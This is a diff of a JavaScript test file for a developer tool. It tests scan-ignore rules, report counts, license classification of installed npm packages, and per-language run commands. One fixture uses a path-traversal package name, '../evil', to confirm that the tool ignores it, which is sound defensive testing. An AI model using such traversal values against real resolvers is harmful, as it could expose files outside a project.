+    if (sec.junkFindings('**/node_modules/**\n', { dirs: ['node_modules', 'pkg/sub/node_modules'], dsStore: [], logs: [] }).length !== 0) throw new Error('**/node_modules/** must cover nested node_modules')
+    if (sec.scanIgnore('**/secrets/*.pem\n', ['a/b/secrets/k.pem', 'secrets/k.pem']).length !== 0) throw new Error('**/dir/file must match at any depth')
+    if (sec.scanIgnore('**/secrets/*.pem\n', ['a/other/k.pem']).length !== 1) throw new Error('**/dir/file must not match a different folder')
+    // Unchanged: a root-anchored rule still does not reach a nested copy.
+    if (sec.junkFindings('/node_modules\n', { dirs: ['node_modules', 'pkg/node_modules'], dsStore: [], logs: [] }).map((f) => f.file).join() !== 'pkg/node_modules') throw new Error('/node_modules covers only the root one')
+
+    // 5. Compliance report: tidy-up notes are not counted as findings.
+    const rep = (findings) => ({ ok: true, verdict: 'v', filesScanned: 2, findings, findingsTotal: findings.length, coverage: { read: 2, capped: false, reasons: [] } })
+    const low = { severity: 'low', file: 'dist', line: 0, message: 'm' }
+    const md1 = buildComplianceReport('p', 0, rep([low, low]), [], [])
+    if (!/Findings: 0 · Tidy-up notes \(not security problems\): 2/.test(md1)) throw new Error('low-only report must read Findings: 0 + notes: ' + (md1.match(/Files scanned.*/) || [''])[0])
+    const md2 = buildComplianceReport('p', 0, rep([{ severity: 'high', file: 'a.js', line: 1, message: 'm' }, low]), [], [])
+    if (!/Findings: 1 · Tidy-up notes \(not security problems\): 1/.test(md2)) throw new Error('mixed report must count them apart: ' + (md2.match(/Files scanned.*/) || [''])[0])
+    const md3 = buildComplianceReport('p', 0, rep([{ severity: 'high', file: 'a.js', line: 1, message: 'm' }]), [], [])
+    if (!/Findings: 1\s*$/m.test(md3) || /Tidy-up/.test(md3)) throw new Error('no notes → the line is as before: ' + (md3.match(/Files scanned.*/) || [''])[0])
+    return 'Angular app.config + supervisor/php conf.d spared; build-scripts folder spared, real builds found; parent-repo .gitignore honoured (not outside git); **/x/** any depth; compliance counts notes apart'
+  })
+
   await step('Dependency Health: unpinned/duplicate/unused/phantom/no-lockfile; honest wording; malformed ok', async () => {
     const dep = require(path.join(WORKDIR, 'main', 'dependency.js'))
     const indexMod = require(path.join(WORKDIR, 'main', 'index-service.js'))
@@ -3713,6 +4011,138 @@ app.whenReady().then(async () => {
     // Honesty guardrail extends to the new wording (no CVE/vulnerable/out-of-date/malware).
     for (const f of [...ft, ...fh]) if (/\bCVE\b|vulnerab|out of date|malware/i.test(f.message)) throw new Error('new dependency wording over-claims a threat: ' + f.message)
     return 'unpinned/duplicate/unused/phantom/lockfile + typosquat(safe)/heavyweight(deps)/overlap(once); honest; malformed ok'
+  })
+
+  await step('Dependency Health licenses: offline copyleft/missing from node_modules; OR-with-permissive spared; silent without node_modules; advisory only', async () => {
+    const dep = require(path.join(WORKDIR, 'main', 'dependency.js'))
+    const indexMod = require(path.join(WORKDIR, 'main', 'index-service.js'))
+    const { buildActionPlan, depInstallBreakers, buildShipReadiness, fixInstruction } = require(path.join(WORKDIR, 'shared', 'actionplan.js'))
+    // --- pure classifier: SPDX expressions + legacy shapes ---
+    const lvl = (x) => dep.classifyLicense(x)
+    const want = (x, l) => { if (lvl(x) !== l) throw new Error(`classifyLicense(${JSON.stringify(x)}) should be ${l}, got ${lvl(x)}`) }
+    for (const x of ['GPL-3.0', 'GPL-2.0-or-later', 'AGPL-3.0-only', 'SSPL-1.0', 'GNU General Public License v3', 'GPL-3.0 OR Commercial', 'MIT AND GPL-2.0', '(MIT OR Apache-2.0) AND AGPL-3.0']) want(x, 'strong')
+    for (const x of ['LGPL-2.1', 'LGPL-3.0-or-later', 'MPL-2.0', 'EPL-2.0', 'GPL-2.0-only WITH Classpath-exception-2.0', 'LGPL-3.0 OR GPL-3.0']) want(x, 'weak')
+    for (const x of ['MIT', 'ISC', 'Apache-2.0', 'BSD-3-Clause', 'Unlicense', '(GPL-3.0 OR MIT)', 'MIT OR GPL-2.0-only', 'Dual MIT/GPL', 'Apache 2.0', '(LGPL-2.1 OR MIT) AND BSD-2-Clause']) want(x, 'permissive')
+    for (const x of [null, undefined, '', '   ', 'UNLICENSED', 'unlicensed']) want(x, 'missing')
+    for (const x of ['SEE LICENSE IN LICENSE.txt', 'Custom-Proprietary', ')(', 'OR OR']) want(x, 'unknown') // never guess
+    // declaredLicense: string / legacy {type} object / legacy "licenses" array (a list = a choice).
+    if (dep.declaredLicense({ license: { type: 'GPL-3.0', url: 'x' } }) !== 'GPL-3.0') throw new Error('legacy {type} license object must be read')
+    if (lvl(dep.declaredLicense({ licenses: [{ type: 'MIT' }, { type: 'GPL-2.0' }] })) !== 'permissive') throw new Error('legacy licenses array with a permissive option must not be flagged')
+    if (lvl(dep.declaredLicense({ licenses: [{ type: 'GPL-2.0', url: 'u' }] })) !== 'strong') throw new Error('legacy licenses array [GPL] must be strong')
+    if (dep.declaredLicense({}) !== null || dep.declaredLicense(null) !== null || dep.declaredLicense({ license: 42 }) !== null) throw new Error('no declared license → null')
+    // licenseFinding: malformed json → null (no throw); permissive → null.
+    if (dep.licenseFinding('x', '{ nope') !== null || dep.licenseFinding('x', '[]') !== null || dep.licenseFinding('x', 'null') !== null) throw new Error('malformed installed package.json must yield no finding')
+    if (dep.licenseFinding('x', JSON.stringify({ license: 'MIT' })) !== null) throw new Error('MIT must not be flagged')
+
+    // --- end-to-end over a real fixture ---
+    const lp = path.join(WORKDIR, 'licproj')
+    fs.mkdirSync(path.join(lp, 'src'), { recursive: true })
+    const deps = { 'gpl-lib': '1.0.0', 'agpl-lib': '1.0.0', 'lgpl-lib': '1.0.0', 'mpl-lib': '1.0.0', 'mit-lib': '1.0.0', 'dual-lib': '1.0.0', '@scope/gpl-scoped': '1.0.0', 'nolic-lib': '1.0.0', 'unlicensed-lib': '1.0.0', 'legacy-obj': '1.0.0', 'legacy-arr': '1.0.0', 'broken-lib': '1.0.0', 'not-installed': '1.0.0', 'custom-lib': '1.0.0', 'local-lib': 'file:../local-lib', '../evil': '1.0.0' }
+    const used = Object.keys(deps).filter((n) => !n.startsWith('.'))
+    fs.writeFileSync(path.join(lp, 'package.json'), JSON.stringify({ dependencies: deps, devDependencies: { 'dev-gpl': '1.0.0' } }))
+    fs.writeFileSync(path.join(lp, 'package-lock.json'), '{"lockfileVersion":3}')
+    fs.writeFileSync(path.join(lp, 'src/app.js'), used.map((n, i) => `const m${i} = require('${n}')`).join('\n') + "\nconst d = require('dev-gpl')\nmodule.exports = {}\n")
+    indexMod.buildProjectIndex(lp)
+    // 1) NO node_modules → nothing at all is said about licenses (never guess).
+    const before = dep.dependencyAudit(lp)
+    if (before.findings.some((f) => /^license-/.test(f.kind))) throw new Error('no node_modules → must say NOTHING about licenses: ' + JSON.stringify(before.findings))
+    if (before.licensesChecked !== null) throw new Error('no node_modules → licensesChecked must be null, got ' + before.licensesChecked)
+    if (/licen/i.test(before.verdict)) throw new Error('verdict must not mention licenses when they were not checked')
+    // 2) install fixtures
+    const inst = (name, body) => { const d = path.join(lp, 'node_modules', name); fs.mkdirSync(d, { recursive: true }); fs.writeFileSync(path.join(d, 'package.json'), typeof body === 'string' ? body : JSON.stringify({ name, version: '1.0.0', ...body })) }
+    inst('gpl-lib', { license: 'GPL-3.0-or-later' })
+    inst('agpl-lib', { license: 'AGPL-3.0' })
+    inst('lgpl-lib', { license: 'LGPL-2.1' })
+    inst('mpl-lib', { license: 'MPL-2.0' })
+    inst('mit-lib', { license: 'MIT' })
+    inst('dual-lib', { license: '(GPL-3.0 OR MIT)' })
+    inst('@scope/gpl-scoped', { license: 'GPL-2.0' })
+    inst('nolic-lib', {})
+    inst('unlicensed-lib', { license: 'UNLICENSED' })
+    inst('legacy-obj', { license: { type: 'AGPL-3.0', url: 'https://example.invalid' } })
+    inst('legacy-arr', { licenses: [{ type: 'GPL-2.0' }, { type: 'MIT' }] })
+    inst('broken-lib', '{ this is not json')
+    inst('custom-lib', { license: 'SEE LICENSE IN LICENSE.md' })
+    inst('local-lib', { license: 'GPL-3.0' }) // file: spec = the user's own package → skipped
+    inst('dev-gpl', { license: 'GPL-3.0' }) // devDependency = a build tool, not shipped → skipped
+    fs.writeFileSync(path.join(lp, 'evil-marker.json'), '{}')
+    const rep = dep.dependencyAudit(lp)
+    const lic = rep.findings.filter((f) => /^license-/.test(f.kind))
+    const get = (n) => lic.filter((f) => f.package === n)
+    const expectOne = (n, kind, sev) => { const g = get(n); if (g.length !== 1 || g[0].kind !== kind || g[0].severity !== sev) throw new Error(`${n} should be ONE ${kind}/${sev}: ` + JSON.stringify(g)) }
+    expectOne('gpl-lib', 'license-copyleft', 'medium')
+    expectOne('agpl-lib', 'license-copyleft', 'medium')
+    expectOne('@scope/gpl-scoped', 'license-copyleft', 'medium')
+    expectOne('legacy-obj', 'license-copyleft', 'medium')
+    expectOne('lgpl-lib', 'license-copyleft', 'low')
+    expectOne('mpl-lib', 'license-copyleft', 'low')
+    expectOne('nolic-lib', 'license-missing', 'low')
+    expectOne('unlicensed-lib', 'license-missing', 'low')
+    for (const quiet of ['mit-lib', 'dual-lib', 'legacy-arr', 'broken-lib', 'not-installed', 'custom-lib', 'local-lib', 'dev-gpl', '../evil'])
+      if (get(quiet).length) throw new Error(quiet + ' must NOT get a license finding: ' + JSON.stringify(get(quiet)))
+    if (lic.length !== 8) throw new Error('expected exactly 8 license findings, got ' + lic.length + ': ' + JSON.stringify(lic.map((f) => f.package)))
+    if (rep.licensesChecked !== 13) throw new Error('licensesChecked should count the 13 installed direct deps actually read, got ' + rep.licensesChecked)
+    // Wording: plain + advisory. Copyleft says "sharing conditions; check before selling a closed product".
+    for (const f of lic) {
+      if (/illegal|violat|unlawful|infring|lawsuit|sue[ds]?\b|must not use|forbidden|\bCVE\b|vulnerab|malware/i.test(f.message)) throw new Error('license wording must be advisory, never an accusation: ' + f.message)
+      if (f.kind === 'license-copyleft' && !/sharing conditions.*check before selling a closed product/.test(f.message)) throw new Error('copyleft wording off: ' + f.message)
+      if (f.kind === 'license-missing' && !/check/i.test(f.message)) throw new Error('missing-license wording off: ' + f.message)
+    }
+    if (!/GPL-3\.0-or-later/.test(get('gpl-lib')[0].message)) throw new Error('the declared license should be quoted so the user can look it up')
+    // Sorted with the rest: medium license notes come before low ones.
+    const sev = rep.findings.map((f) => ({ high: 3, medium: 2, low: 1 })[f.severity])
+    if (sev.some((v, i) => i && v > sev[i - 1])) throw new Error('findings must stay sorted by severity after licenses are merged in')
+    // License notes are never "could break an install" and never high.
+    if (lic.some((f) => f.severity === 'high')) throw new Error('a license note must never be high severity')
+    if (/could break an install/.test(rep.verdict)) throw new Error('license notes must not be worded as install-breakers: ' + rep.verdict)
+    // A long/odd license string is bounded and stripped of markup/control characters.
+    const odd = dep.licenseFinding('odd', JSON.stringify({ license: 'GPL-3.0 ' + '<b>"x"</b>\n'.repeat(60) }))
+    if (!odd || odd.message.length > 320 || /[<>\n]/.test(odd.message)) throw new Error('license label must be bounded + sanitised: ' + (odd && odd.message.length))
+    // Bounded: only the first 400 direct deps are read.
+    const many = {}
+    for (let i = 0; i < 450; i++) many['bulk-' + i] = '1.0.0'
+    const bp = path.join(WORKDIR, 'licbulk')
+    for (const n of Object.keys(many)) { const d = path.join(bp, 'node_modules', n); fs.mkdirSync(d, { recursive: true }); fs.writeFileSync(path.join(d, 'package.json'), '{"license":"GPL-3.0"}') }
+    const bulk = dep.licenseFindings(bp, JSON.stringify({ dependencies: many }))
+    if (bulk.checked !== 400 || bulk.findings.length !== 400) throw new Error('license read must be capped at 400 packages: ' + bulk.checked)
+    if (dep.licenseFindings(bp, '{ nope').findings.length !== 0) throw new Error('malformed root manifest must not throw')
+
+    // --- Action Plan: license notes are advisory, never install-breakers, never a "tidy" item ---
+    const licOnly = { ok: false, verdict: '', depCount: 2, hasLockfile: true, findings: lic }
+    if (depInstallBreakers(licOnly).length !== 0) throw new Error('license findings must never be install-breakers')
+    const plan = buildActionPlan({ dependency: licOnly })
+    const item = plan.items.find((i) => i.kind === 'deps')
+    if (!item || !/licens/i.test(item.title) || item.severity === 'high' || item.severity === 'critical') throw new Error('license-only report → a non-blocking "Check package licenses" item: ' + JSON.stringify(item))
+    if (/tidy|install/i.test(item.title + item.detail)) throw new Error('license item must not describe tidy/install work: ' + JSON.stringify(item))
+    const cleanSec = { ok: true, verdict: '', findings: [], filesScanned: 1 }
+    const sig = { security: cleanSec, dependency: licOnly }
+    if (buildShipReadiness(buildActionPlan(sig), sig).band === 'red') throw new Error('license notes alone must never turn Ship-Readiness RED')
+    const ins = fixInstruction(item, sig)
+    if (!/licens/i.test(ins) || !/without asking/i.test(ins) || /never imported|Generate a lockfile|wildcard/i.test(ins)) throw new Error('license item must seed a license-review instruction: ' + ins)
+    // --- reviewer regressions (each reproduced on a fixture before the fix) ---
+    // One-word legacy choices ("MIT/GPL") offer a permissive option → not flagged; a URL is not a choice list.
+    for (const x of ['MIT/GPL', 'GPL/MIT', 'MIT,GPL', 'MIT/GPL-3.0/Commercial']) want(x, 'permissive')
+    want('GPL-2.0/GPL-3.0', 'strong'); want('http://www.gnu.org/licenses/gpl-3.0.html', 'strong'); want('http://www.gnu.org/licenses/lgpl.html', 'weak')
+    // "Lesser GPL" is the LGPL (low), never the full GPL; bare "EPL" is recognised.
+    want('GNU Lesser GPL v3', 'weak'); want('EPL', 'weak'); want('EPL 2.0', 'weak')
+    // A byte-order mark must not hide a declared license.
+    const bom = dep.licenseFinding('bom', '\ufeff{"license":"GPL-3.0"}')
+    if (!bom || bom.kind !== 'license-copyleft') throw new Error('a BOM-prefixed package.json must still be read: ' + JSON.stringify(bom))
+    // No "license" field but a LICENSE file ships with the package → it DOES state terms: say nothing.
+    // (UNLICENSED stays flagged even with a file; no field and no file stays flagged.)
+    const fp = path.join(WORKDIR, 'licfile')
+    const inst2 = (name, body, file) => { const d = path.join(fp, 'node_modules', name); fs.mkdirSync(d, { recursive: true }); fs.writeFileSync(path.join(d, 'package.json'), JSON.stringify(body)); if (file) fs.writeFileSync(path.join(d, file), 'MIT License') }
+    inst2('file-upper', {}, 'LICENSE'); inst2('file-md', {}, 'license.md'); inst2('file-copying', {}, 'COPYING'); inst2('file-none', {}); inst2('file-unlic', { license: 'UNLICENSED' }, 'LICENSE'); inst2('file-other', {}, 'licensing-notes-not-a-license.txt')
+    const fr = dep.licenseFindings(fp, JSON.stringify({ dependencies: { 'file-upper': '1', 'file-md': '1', 'file-copying': '1', 'file-none': '1', 'file-unlic': '1', 'file-other': '1' } }))
+    const flagged = fr.findings.map((f) => f.package).sort().join(',')
+    if (flagged !== 'file-none,file-other,file-unlic') throw new Error('a package that ships a LICENSE file must not be called unlicensed; got: ' + flagged)
+    if (fr.checked !== 6) throw new Error('all 6 installed packages should count as checked, got ' + fr.checked)
+    // Mixed report: the "Tidy" item must not count license notes as tidy work.
+    const mixed = { ok: false, verdict: '', depCount: 3, hasLockfile: true, findings: [{ severity: 'low', kind: 'unused', package: 'u', message: 'm' }, ...lic] }
+    const tidy = buildActionPlan({ dependency: mixed }).items.find((i) => i.kind === 'deps')
+    if (!tidy || !/tidy/i.test(tidy.title) || !/^1 dependency note\b/.test(tidy.detail)) throw new Error('mixed report → Tidy item counting ONLY the non-license note: ' + JSON.stringify(tidy))
+    if (depInstallBreakers(mixed).length !== 0) throw new Error('mixed report: license notes must never be install-breakers')
+    return '8 findings on fixture (GPL/AGPL medium, LGPL/MPL low, missing/UNLICENSED low); OR-MIT, legacy array, custom, broken, dev, local, uninstalled all silent; no node_modules → silent; capped at 400; plan item advisory; MIT/GPL one-word choice spared; LICENSE file → silent; BOM read; tidy count excludes license notes'
   })
 
   await step('Generate tests: deterministic *.test skeleton (right runner/import/TODO; never overwrites)', async () => {
@@ -3828,6 +4258,198 @@ app.whenReady().then(async () => {
     const pyLive = await rbMod.runbook(pyp)
     if (!pyLive.steps.some((s) => /pip install/.test(s.command || '')) || !pyLive.steps.some((s) => s.kind === 'start' && /python/.test(s.command || ''))) throw new Error('e2e python runbook wrong: ' + JSON.stringify(pyLive))
     return 'phantom=blocker; env; db; node start; static; unknown≠ready; broken=JS; PYTHON pip+guessed-start(never THE cmd)/django/poetry/no-entry; node-primary mixed; e2e'
+  })
+
+  await step('Run Doctor (more stacks): Go/Rust/PHP/Ruby/Java/.NET/compose-only; guesses never green; Node-primary kept; e2e', async () => {
+    const { buildRunbook } = require(path.join(WORKDIR, 'shared', 'runbook.js'))
+    const base = { hasPackageJson: false, hasLockfile: false, scripts: {}, phantomPackages: [], missingEnv: [], hasEnvFile: false, hasEnvExample: false, dbModels: 0, isStaticHtml: false, partial: false }
+    const rb = (extra) => buildRunbook({ ...base, ...extra })
+    const cmds = (r) => r.steps.map((s) => s.command).filter(Boolean)
+    const startOf = (r) => r.steps.find((s) => s.kind === 'start' && s.command)
+    // A SURE start: exact install + start commands, not a guess, verdict names the command, and it is
+    // never a green "ready" (there is always an install step first).
+    const sure = (name, r, install, start) => {
+      const st = startOf(r)
+      if (!cmds(r).includes(install)) throw new Error(name + ': install command ' + install + ' missing: ' + JSON.stringify(r.steps))
+      if (!st || st.command !== start || st.guess) throw new Error(name + ': start must be the sure command ' + start + ': ' + JSON.stringify(st))
+      if (r.ready !== 'setup-needed' || !r.verdict.includes('run ' + start)) throw new Error(name + ': verdict/ready wrong: ' + JSON.stringify({ ready: r.ready, verdict: r.verdict }))
+    }
+    // A GUESSED start: flagged guess, hedged wording, never green, and the verdict never states it as THE command.
+    const guessed = (name, r, start) => {
+      const st = startOf(r)
+      if (!st || st.command !== start || st.guess !== true) throw new Error(name + ': start must be a GUESS ' + start + ': ' + JSON.stringify(st))
+      if (!/guess/i.test(st.title + st.detail) || !/README/.test(st.detail)) throw new Error(name + ': a guess must say so and point at the README: ' + JSON.stringify(st))
+      if (r.ready === 'ready' || /Looks ready/.test(r.verdict) || r.verdict.includes('run ' + start + '.')) throw new Error(name + ': a guess must not read as ready/THE command: ' + JSON.stringify({ ready: r.ready, verdict: r.verdict }))
+    }
+    // No start command at all: says so, not green.
+    const noStart = (name, r) => {
+      if (startOf(r) || r.ready === 'ready' || !/README/.test(r.verdict)) throw new Error(name + ': must have no start command, not be ready, and point at the README: ' + JSON.stringify(r))
+    }
+
+    // Go
+    sure('go root main', rb({ hasGoMod: true, goMainDirs: ['.'] }), 'go mod download', 'go run .')
+    sure('go cmd main', rb({ hasGoMod: true, goMainDirs: ['cmd/server'] }), 'go mod download', 'go run ./cmd/server')
+    guessed('go several mains', rb({ hasGoMod: true, goMainDirs: ['cmd/api', 'cmd/worker'] }), 'go run ./cmd/api')
+    noStart('go library', rb({ hasGoMod: true, goMainDirs: [] }))
+    // Rust
+    sure('rust bin', rb({ hasCargoToml: true, cargoHasBin: true }), 'cargo build', 'cargo run')
+    const ws = rb({ hasCargoToml: true, cargoHasBin: false, cargoWorkspace: true })
+    guessed('rust workspace', ws, 'cargo run')
+    if (!/-p <name>/.test(startOf(ws).detail)) throw new Error('rust workspace guess should mention -p: ' + startOf(ws).detail)
+    guessed('rust no-bin', rb({ hasCargoToml: true, cargoHasBin: false }), 'cargo run')
+    // PHP
+    sure('laravel', rb({ hasComposerJson: true, hasArtisan: true, phpEntry: 'public/index.php' }), 'composer install', 'php artisan serve')
+    guessed('php public/', rb({ hasComposerJson: true, phpEntry: 'public/index.php' }), 'php -S localhost:8000 -t public')
+    guessed('php index', rb({ hasComposerJson: true, phpEntry: 'index.php' }), 'php -S localhost:8000')
+    noStart('php library', rb({ hasComposerJson: true }))
+    // Ruby
+    sure('rails', rb({ hasGemfile: true, hasRails: true, hasRackup: true }), 'bundle install', 'bin/rails server')
+    guessed('rack', rb({ hasGemfile: true, hasRackup: true }), 'bundle exec rackup')
+    noStart('ruby gem', rb({ hasGemfile: true }))
+    // Java: Spring Boot is THE command only when its plugin is detected; otherwise a guess / nothing.
+    sure('maven spring plugin', rb({ hasPomXml: true, springBoot: 'plugin' }), 'mvn compile', 'mvn spring-boot:run')
+    sure('maven wrapper', rb({ hasPomXml: true, springBoot: 'plugin', javaWrapper: true }), './mvnw compile', './mvnw spring-boot:run')
+    sure('maven wrapper windows', rb({ hasPomXml: true, springBoot: 'plugin', javaWrapper: true, isWindows: true }), 'mvnw.cmd compile', 'mvnw.cmd spring-boot:run')
+    guessed('maven spring mentioned', rb({ hasPomXml: true, springBoot: 'mentioned' }), 'mvn spring-boot:run')
+    noStart('plain maven', rb({ hasPomXml: true }))
+    sure('gradle spring plugin', rb({ hasGradle: true, springBoot: 'plugin', javaWrapper: true }), './gradlew build', './gradlew bootRun')
+    guessed('gradle spring mentioned', rb({ hasGradle: true, springBoot: 'mentioned' }), 'gradle bootRun')
+    sure('gradle application', rb({ hasGradle: true, gradleApplication: true }), 'gradle build', 'gradle run')
+    noStart('plain gradle', rb({ hasGradle: true }))
+    // .NET
+    sure('dotnet root app', rb({ dotnetProjects: [{ path: 'App.csproj', runnable: true }] }), 'dotnet restore', 'dotnet run')
+    sure('dotnet sln one app', rb({ hasSln: true, dotnetProjects: [{ path: 'src/Api.csproj', runnable: true }, { path: 'lib/Core.csproj', runnable: false }] }), 'dotnet restore', 'dotnet run --project src/Api.csproj')
+    sure('dotnet spaced path', rb({ hasSln: true, dotnetProjects: [{ path: 'My App/My App.csproj', runnable: true }] }), 'dotnet restore', 'dotnet run --project "My App/My App.csproj"')
+    guessed('dotnet several apps', rb({ hasSln: true, dotnetProjects: [{ path: 'a/A.csproj', runnable: true }, { path: 'b/B.csproj', runnable: true }] }), 'dotnet run --project a/A.csproj')
+    // Review fix: a solution whose projects weren't found gets NO start command — a bare `dotnet run`
+    // needs a project file in the folder, so offering it (even as a guess) could only fail.
+    noStart('dotnet sln only', rb({ hasSln: true, dotnetProjects: [] }))
+    // Review fix: a bare `dotnet restore` only works with exactly ONE project/solution file at the top.
+    const restoreOf = (r) => cmds(r).find((c) => c.startsWith('dotnet restore'))
+    if (restoreOf(rb({ hasSln: true, dotnetSolutions: ['App.sln'], dotnetProjects: [{ path: 'App.csproj', runnable: true }] })) !== 'dotnet restore App.sln') throw new Error('sln + root project: restore must name the solution')
+    if (restoreOf(rb({ dotnetProjects: [{ path: 'Api/Api.csproj', runnable: true }] })) !== 'dotnet restore Api/Api.csproj') throw new Error('no top-level project/solution: restore must name the project')
+    const twoSln = rb({ hasSln: true, dotnetSolutions: ['A.sln', 'B.sln'], dotnetProjects: [] })
+    if (restoreOf(twoSln) !== 'dotnet restore' || !/which one to use/.test(twoSln.steps.find((s) => s.kind === 'install').detail)) throw new Error('ambiguous restore must say so: ' + JSON.stringify(twoSln.steps))
+    // Review fix: `go run .` + sentence period read as "go run .." (a different command).
+    const goVerdict = rb({ hasGoMod: true, goMainDirs: ['.'] }).verdict
+    if (goVerdict.includes('go run ..') || !goVerdict.endsWith('go run .')) throw new Error('verdict must not double the dot after `go run .`: ' + goVerdict)
+    // Review fix: a lone Python script does not outrank another stack's real manifest…
+    const goPyScript = rb({ hasGoMod: true, goMainDirs: ['.'], pythonEntry: 'main.py' })
+    if (!cmds(goPyScript).includes('go run .') || cmds(goPyScript).some((c) => /python/.test(c))) throw new Error('go.mod must beat a stray main.py: ' + JSON.stringify(goPyScript.steps))
+    // Review fix: a Jekyll site (Gemfile + _config.yml) gets a hedged guess; Rails still wins.
+    guessed('jekyll', rb({ hasGemfile: true, hasJekyll: true, isStaticHtml: true }), 'bundle exec jekyll serve')
+    sure('rails over jekyll', rb({ hasGemfile: true, hasRails: true, hasJekyll: true }), 'bundle install', 'bin/rails server')
+    noStart('dotnet library', rb({ dotnetProjects: [{ path: 'Lib.csproj', runnable: false }] }))
+    // Compose-only: docker compose up, with a "make sure Docker is running" step that does NOT claim
+    // Docker is missing or present (we never probe) and keeps it off green.
+    const comp = rb({ composeFile: 'docker-compose.yml' })
+    const compStart = startOf(comp)
+    if (!compStart || compStart.command !== 'docker compose up' || compStart.guess || !/docker-compose\.yml/.test(compStart.detail)) throw new Error('compose-only start wrong: ' + JSON.stringify(comp.steps))
+    const dockerStep = comp.steps.find((s) => /Docker is running/.test(s.title))
+    if (!dockerStep || dockerStep.severity !== 'setup' || dockerStep.command || !/hasn't checked/.test(dockerStep.detail) || /not installed|is installed\b/.test(dockerStep.detail.replace("hasn't checked whether Docker is installed", ''))) throw new Error('compose-only must hedge about Docker, not assert: ' + JSON.stringify(dockerStep))
+    if (comp.ready !== 'setup-needed') throw new Error('compose-only must not be green: ' + comp.ready)
+    // Compose beside another manifest is NOT compose-only: the manifest's stack drives.
+    if (cmds(rb({ composeFile: 'compose.yaml', hasGoMod: true, goMainDirs: ['.'] })).includes('docker compose up')) throw new Error('compose + go.mod must stay Go, not docker compose up')
+    if (cmds(rb({ composeFile: 'compose.yaml', hasRequirementsTxt: true, pythonEntry: 'main.py' })).includes('docker compose up')) throw new Error('compose + Python must stay Python')
+    // A manifest beats a stray index.html (previously: "Static site — just open index.html").
+    const phpHtml = rb({ hasComposerJson: true, hasArtisan: true, isStaticHtml: true })
+    if (/Static site/.test(phpHtml.verdict) || !cmds(phpHtml).includes('php artisan serve')) throw new Error('a manifest must beat a stray index.html: ' + JSON.stringify(phpHtml))
+    // Missing toolchains are never asserted anywhere (we don't probe).
+    for (const r of [rb({ hasGoMod: true, goMainDirs: ['.'] }), rb({ hasCargoToml: true }), rb({ hasComposerJson: true }), rb({ hasGemfile: true }), rb({ hasPomXml: true }), rb({ hasSln: true }), comp])
+      for (const s of r.steps) if (/\b(is|are)(n't| not) installed|not found|missing\b/i.test(s.title + ' ' + s.detail) || s.severity === 'blocker') throw new Error('must not assert a missing toolchain: ' + JSON.stringify(s))
+
+    // Node stays primary when package.json exists: same commands as without the other manifest, plus ONE
+    // command-less note (so a Laravel/Rails back-end isn't silently ignored and can't become THE command).
+    const nodeOnly = buildRunbook({ ...base, hasPackageJson: true, hasLockfile: true, scripts: { dev: 'vite' } })
+    const nodeLaravel = buildRunbook({ ...base, hasPackageJson: true, hasLockfile: true, scripts: { dev: 'vite' }, hasComposerJson: true, hasArtisan: true, composeFile: 'docker-compose.yml' })
+    if (JSON.stringify(cmds(nodeLaravel)) !== JSON.stringify(['npm install', 'npm run dev']) || nodeLaravel.verdict !== nodeOnly.verdict || nodeLaravel.ready !== nodeOnly.ready) throw new Error('package.json must keep the project Node-primary: ' + JSON.stringify(nodeLaravel))
+    const note = nodeLaravel.steps.find((s) => /also has PHP/.test(s.title))
+    if (!note || note.command || !/guess/.test(note.detail) || !/php artisan serve/.test(note.detail)) throw new Error('mixed Node+PHP needs a command-less hedged note: ' + JSON.stringify(nodeLaravel.steps))
+    if (JSON.stringify(nodeOnly.steps) !== JSON.stringify(nodeLaravel.steps.filter((s) => s !== note))) throw new Error('the Node steps themselves must be unchanged in a mixed project')
+    // Python keeps priority over the new stacks (existing behaviour), first-listed stack wins among the new ones.
+    const pyGo = rb({ hasRequirementsTxt: true, pythonEntry: 'main.py', hasGoMod: true, goMainDirs: ['.'] })
+    if (!cmds(pyGo).includes('pip install -r requirements.txt') || cmds(pyGo).includes('go run .')) throw new Error('Python must stay primary over Go: ' + JSON.stringify(pyGo.steps))
+    // Still unknown when nothing is detected — the new fields alone must not invent a project.
+    const unk = rb({ goMainDirs: ['.'], cargoHasBin: true, hasArtisan: true, hasRails: true, springBoot: 'plugin', dotnetProjects: [] })
+    if (unk.steps.length !== 1 || !/^Couldn't detect/.test(unk.steps[0].title) || unk.ready === 'ready') throw new Error('no manifest must stay "couldn\'t detect": ' + JSON.stringify(unk))
+
+    // ── e2e: real fixture folders through the main-process gatherer ──
+    const rbMod = require(path.join(WORKDIR, 'main', 'runbook.js'))
+    const indexMod = require(path.join(WORKDIR, 'main', 'index-service.js'))
+    let n = 0
+    const fixture = async (files) => {
+      const dir = path.join(WORKDIR, 'runstack-' + n++)
+      for (const [rel, body] of Object.entries(files)) {
+        fs.mkdirSync(path.dirname(path.join(dir, rel)), { recursive: true })
+        fs.writeFileSync(path.join(dir, rel), body)
+      }
+      indexMod.buildProjectIndex(dir)
+      return rbMod.runbook(dir)
+    }
+    const goMain = 'package main\n\nfunc main() {}\n'
+    sure('e2e go', await fixture({ 'go.mod': 'module x\n\ngo 1.22\n', 'main.go': goMain }), 'go mod download', 'go run .')
+    sure('e2e go cmd', await fixture({ 'go.mod': 'module x\n', 'cmd/api/main.go': goMain, 'pkg/lib.go': 'package pkg\n' }), 'go mod download', 'go run ./cmd/api')
+    noStart('e2e go lib', await fixture({ 'go.mod': 'module x\n', 'lib.go': 'package x\n\nfunc Main() {}\n', 'lib_test.go': goMain }))
+    sure('e2e rust', await fixture({ 'Cargo.toml': '[package]\nname = "x"\nversion = "0.1.0"\n', 'src/main.rs': 'fn main() {}\n' }), 'cargo build', 'cargo run')
+    guessed('e2e rust workspace', await fixture({ 'Cargo.toml': '[workspace]\nmembers = ["a", "b"]\n', 'a/Cargo.toml': '[package]\nname = "a"\n', 'a/src/main.rs': 'fn main() {}\n' }), 'cargo run')
+    guessed('e2e rust lib', await fixture({ 'Cargo.toml': '[package]\nname = "x"\n# [[bin]]\n', 'src/lib.rs': '' }), 'cargo run')
+    guessed('e2e rust two bins', await fixture({ 'Cargo.toml': '[package]\nname = "x"\n', 'src/bin/a.rs': 'fn main() {}\n', 'src/bin/b.rs': 'fn main() {}\n' }), 'cargo run')
+    sure('e2e laravel', await fixture({ 'composer.json': '{"require":{"laravel/framework":"^11.0"}}', artisan: '#!/usr/bin/env php\n<?php\n', 'public/index.php': '<?php\n', 'index.html': '<html></html>' }), 'composer install', 'php artisan serve')
+    guessed('e2e php', await fixture({ 'composer.json': '{}', 'public/index.php': '<?php\n' }), 'php -S localhost:8000 -t public')
